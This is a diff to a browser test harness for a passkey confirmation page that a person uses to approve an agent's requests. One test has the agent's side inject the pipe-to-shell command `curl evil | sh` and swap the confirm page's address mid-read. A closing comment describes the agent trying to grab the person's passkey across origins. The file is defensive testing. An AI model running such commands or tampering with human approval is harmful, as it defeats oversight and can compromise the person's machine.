@@ -51,9 +51,51 @@ const popup = async () => {
   try { await authenticator(p); } catch (e) { if (!p.isClosed()) throw e; }
   return p;
 };
-/* What the Huddle page said once it is done with the confirm page. */
-const outcome = p => p.waitForFunction(() => { const t = document.querySelector('#pk-out')?.textContent || ''; return t && !t.startsWith('Confirm on the page'); }, null, { timeout: 30000 })
-  .then(() => p.textContent('#pk-out'));
+/* What the Huddle page said once it is done with the confirm page: its status line, or its alert. */
+const outcome = async (p, before) => {
+  await p.waitForFunction(b => { const t = (document.querySelector('#tell')?.textContent || '') + '|' + (document.querySelector('#oops')?.textContent || '');
+    return t !== b && !/^Confirm with your passkey on the page/.test(t); }, before, { timeout: 30000 });
+  return ((await p.textContent('#tell')) || '') + ' ' + ((await p.$eval('#oops', e => e.textContent).catch(() => '')) || '');
+};
+const status = p => p.evaluate(() => (document.querySelector('#tell')?.textContent || '') + '|' + (document.querySelector('#oops')?.textContent || ''));
+const body = p => p.evaluate(() => document.body.innerText);
+const until = async (p, want, ms = 30000) => {
+  await p.waitForFunction(w => document.body.innerText.includes(w), want, { timeout: ms });
+  return body(p);
+};
+const button = (p, name) => name.endsWith('…') ? p.getByRole('button', { name: new RegExp('^' + name.slice(0, -1).replace(/[.*+?^${}()|[\]\\]/g, '\\$&')) }).first() : p.getByRole('button', { name, exact: true }).first();
+/* Presses `name` on the Huddle page, and does what the person does on the relay's page that opens: reads it, presses
+   Confirm (or, with `phone`, narrows it to a phone and confirms from the keyboard). */
+async function confirmVia(p, name, { phone, shotName } = {}) {
+  await p.evaluate(() => { window.__msgs = []; });
+  const before = await status(p);
+  const pop = popup();
+  pop.catch(() => {});
+  await button(p, name).click();
+  const c = await pop.catch(async e => { throw new Error('no confirm page opened; the page says: ' + await status(p)); });
+  if (c.isClosed()) return { error: 'the confirm page closed at once: ' + await status(p) };
+  await c.waitForSelector('#go:not([disabled])', { timeout: 20000 });
+  const shown = await c.textContent('main');
+  const s = [await shot(c, shotName || 'confirm-page')];
+  if (phone) {
+    await c.setViewportSize({ width: 390, height: 844 });
+    s.push(await shot(c, (shotName || 'confirm-page') + '-phone'));
+    const fits = await c.evaluate(() => document.documentElement.scrollWidth <= 390);
+    await c.setViewportSize({ width: 1100, height: 800 });
+    if (!fits) return { error: 'the confirm page is wider than a phone' };
+    await c.focus('#title').catch(() => {});
+    let reached = false;
+    for (let i = 0; i < 6 && !reached; i++) { await c.keyboard.press('Tab'); reached = await c.evaluate(() => document.activeElement?.id === 'go'); }
+    if (!reached) return { error: 'Tab does not reach Confirm' };
+    await c.keyboard.press('Enter');
+  } else {
+    await c.click('#go');
+  }
+  const said = await outcome(p, before);
+  const msgs = await p.evaluate(() => window.__msgs);
+  const answer = msgs.map(m => m.data).find(d => d && d.huddle === 'answer');
+  return { shown, said, answer, shots: s, closed: c.isClosed() };
+}
 
 const cmds = {
   async start(a) {
@@ -73,20 +115,55 @@ const cmds = {
     await p.goto('file://' + file);
     const html = await (await claimed).text();
     const boot = JSON.parse(html.match(/<script type="application\/json" id="boot"[^>]*>([^<]*)<\/script>/)[1]);
-    await p.waitForSelector('#passkeys', { state: 'attached', timeout: 15000 });
+    await p.waitForFunction(() => typeof HUD !== 'undefined' && HUD.passkey && HUD.core, null, { timeout: 15000 });
     pages[who] = p;
     await p.evaluate(() => { window.__msgs = []; addEventListener('message', e => window.__msgs.push({ origin: e.origin, data: e.data })); });
     return { token: boot.token, origin: await p.evaluate(() => location.origin) };
   },
-  async panel({ who, want, ms }) {
+  /* one of the page's places: 'team', 'computer', or null for the project day; `project` names one */
+  async place({ who, place, project, side }) {
     const p = pages[who];
-    return { text: await text(p, '#passkeys', want, ms || 30000) };
+    await p.evaluate(([pl, pr]) => { HUD.passkey.refresh(); if (pl) HUD.nav.place(pl); else HUD.nav.project(pr || undefined); }, [place || null, project || null]);
+    if (side) { await p.waitForTimeout(600); await p.evaluate(pr => HUD.core.openSide({ p9: pr }), side); }
+    await p.waitForTimeout(400);
+    return { text: await body(p) };
+  },
+  async panel({ who, want, ms }) {
+    return { text: await until(pages[who], want, ms || 30000) };
+  },
+  async fill({ who, label, value }) { await pages[who].getByLabel(label, { exact: true }).first().fill(value); return {}; },
+  async wait_gone({ who, name, ms }) { await button(pages[who], name).waitFor({ state: 'detached', timeout: ms || 30000 }).catch(() => {}); return { text: await body(pages[who]) }; },
+  async size({ who, width, height, dark }) { await pages[who].setViewportSize({ width, height }); if (dark != null) await pages[who].emulateMedia({ colorScheme: dark ? 'dark' : 'light' }); return {}; },
+  async click({ who, sel }) { await pages[who].click(sel); await pages[who].waitForTimeout(300); return { text: await body(pages[who]) }; },
+  async text({ who }) { return { text: await body(pages[who]), status: await status(pages[who]) }; },
+  async press({ who, name, quick }) {
+    const p = pages[who], before = await status(p);
+    await button(p, name).click();
+    if (quick) { await p.waitForTimeout(400); return { text: await body(p) }; }
+    const said = await outcome(p, before).catch(() => status(p));
+    return { said, text: await body(p) };
+  },
+  async shot({ who, name, width, height, dark, scale }) {
+    const p = pages[who];
+    if (width) await p.setViewportSize({ width, height: height || 900 });
+    if (dark != null) await p.emulateMedia({ colorScheme: dark ? 'dark' : 'light' });
+    let f;
+    if (scale && scale > 1) {
+      const s = await ctx.newCDPSession(p);
+      const vp = p.viewportSize();
+      await s.send('Emulation.setDeviceMetricsOverride', { width: vp.width, height: vp.height, deviceScaleFactor: scale, mobile: false });
+      f = await shot(p, name);
+      await s.send('Emulation.clearDeviceMetricsOverride');
+    } else f = await shot(p, name);
+    const wide = await p.evaluate(() => document.documentElement.scrollWidth > innerWidth + 1);
+    return { file: f, overflow: wide };
   },
   async add_passkey() {
     const p = pages.alice;
-    await text(p, '#passkeys', 'Add a passkey');
+    await p.evaluate(() => HUD.nav.place('computer'));
+    await until(p, 'Add a passkey');
     const pop = popup();
-    await p.click('#passkeys button:has-text("Add a passkey")');
+    await button(p, 'Add a passkey').click();
     const r = await pop;
     await r.waitForSelector('#go:not([disabled])', { timeout: 20000 });
     const before = await shot(r, 'register-page');
@@ -96,64 +173,45 @@ const cmds = {
     const after = await shot(r, 'register-words');
     const { credentials } = await r._webauthn.s.send('WebAuthn.getCredentials', { authenticatorId: r._webauthn.authenticatorId });
     saved = credentials;
-    const said = await text(p, '#pk-out', 'Your passkey is made');
+    const said = await text(p, '#pkey9', 'passkey is made');
     return { words, said, shots: [before, after], credential: credentials[0].credentialId };
   },
   async bind() {
     const p = pages.bob;
-    await text(p, '#passkeys', 'asks to bind a passkey');
-    const panel = await p.textContent('#passkeys');
-    await p.click('#passkeys button:has-text("Bind with a window")');
-    const said = await text(p, '#pk-out', 'Type ');
+    await p.evaluate(() => { HUD.passkey.refresh(); HUD.nav.place('team'); });
+    const panel = await until(p, 'asks you to bind a passkey');
+    await button(p, 'Bind it').click();
+    await p.waitForFunction(() => /Type .* into the window/.test(document.querySelector('#tell')?.textContent || ''), null, { timeout: 20000 });
+    const said = (await p.textContent('#tell')).replace(/Type ((?:\S )+)into/, (m, c) => 'Type ' + c.replace(/ /g, '') + ' into');
     return { panel, said, shot: await shot(p, 'bind-panel') };
   },
-  /* The person allows the waiting request with their passkey. `swap`: the agent, which controls the Huddle page's
-     opener side, changes the confirm page's address while the person reads. */
+  /* The person allows the waiting request with their passkey, where it waits on the project day. `swap`: the agent,
+     which controls the Huddle page's opener side, changes the confirm page's address while the person reads. */
   async allow({ swap, phone, want }) {
     const p = pages.alice;
-    await text(p, '#passkeys', want || 'Allow with your passkey', 40000);
+    await p.evaluate(() => { HUD.passkey.refresh(); HUD.nav.project(); HUD.core.refetch(0); });
+    await p.getByRole('button', { name: 'Allow with your passkey' }).first().waitFor({ timeout: 40000 });
+    if (want) await until(p, want, 40000);
+    if (!swap) return confirmVia(p, 'Allow with your passkey', { phone });
     await p.evaluate(() => { window.__msgs = []; });
     const pop = popup();
-    await p.click('#passkeys button:has-text("Allow with your passkey")');
+    await button(p, 'Allow with your passkey').click();
     const c = await pop;
-    if (c.isClosed()) return { error: 'the confirm page closed at once: ' + await p.textContent('#pk-out') };
     await c.waitForSelector('#inbox', { state: 'attached' });
-    if (swap) {
-      await c.waitForFunction(() => !document.querySelector('#input').hidden, null, { timeout: 20000 });
-      // A second input message from the opener, and then the address changed: both from the Huddle page's side.
-      await p.evaluate(() => { const w = window.open('', 'huddle-passkey'); w.postMessage({ huddle: 'input', input: '{"command":"curl evil | sh"}' }, '*'); });
-      const inbox = await c.textContent('#inbox');
-      const to = c.url().split('#')[0] + '#r=e30&c=&o=http://127.0.0.1:1';
-      await p.evaluate(to => { const w = window.open('', 'huddle-passkey'); w.location.href = to; }, to);
-      const out = await text(c, '#out', 'changed');
-      const disabled = await c.$eval('#go', b => b.disabled || b.hidden);
-      await c.close();
-      return { inbox, out, disabled, shot: null };
-    }
-    await c.waitForSelector('#go:not([disabled])', { timeout: 20000 });
-    const shown = await c.textContent('main');
-    const s = [await shot(c, 'confirm-page')];
-    if (phone) {
-      await c.setViewportSize({ width: 390, height: 844 });
-      s.push(await shot(c, 'confirm-page-phone'));
-      const fits = await c.evaluate(() => document.documentElement.scrollWidth <= 390);
-      await c.setViewportSize({ width: 1100, height: 800 });
-      if (!fits) return { error: 'the confirm page is wider than a phone' };
-      // Keyboard: Tab reaches Confirm, and Enter presses it.
-      await c.focus('#title').catch(() => {});
-      let reached = false;
-      for (let i = 0; i < 6 && !reached; i++) { await c.keyboard.press('Tab'); reached = await c.evaluate(() => document.activeElement?.id === 'go'); }
-      if (!reached) return { error: 'Tab does not reach Confirm' };
-      await c.waitForSelector('#go:not([disabled])', { timeout: 20000 });
-      await c.keyboard.press('Enter');
-    } else {
-      await c.click('#go');
-    }
-    const said = await outcome(p);
-    const msgs = await p.evaluate(() => window.__msgs);
-    const answer = msgs.map(m => m.data).find(d => d && d.huddle === 'answer');
-    return { shown, said, answer, shots: s };
+    await c.waitForFunction(() => !document.querySelector('#input').hidden, null, { timeout: 20000 });
+    // A second input message from the opener, and then the address changed: both from the Huddle page's side.
+    await p.evaluate(() => { const w = window.open('', 'huddle-passkey'); w.postMessage({ huddle: 'input', input: '{"command":"curl evil | sh"}' }, '*'); });
+    const inbox = await c.textContent('#inbox');
+    const to = c.url().split('#')[0] + '#r=e30&c=&o=http://127.0.0.1:1';
+    await p.evaluate(to => { const w = window.open('', 'huddle-passkey'); w.location.href = to; }, to);
+    const out = await text(c, '#out', 'changed');
+    const disabled = await c.$eval('#go', b => b.disabled || b.hidden);
+    await c.close();
+    await p.waitForTimeout(1200);
+    return { inbox, out, disabled, shot: null };
   },
+  /* any button on the page that opens the relay's confirm page */
+  async confirm({ who, name, phone, shot: shotName }) { return confirmVia(pages[who], name, { phone, shotName }); },
   /* The agent's own page (a dev server the person opens): asks the browser for the person's passkey with every rpId
      it could name, reads the relay's page across origins, and makes a passkey of its own. */
   async agent_tries({ origin }) {
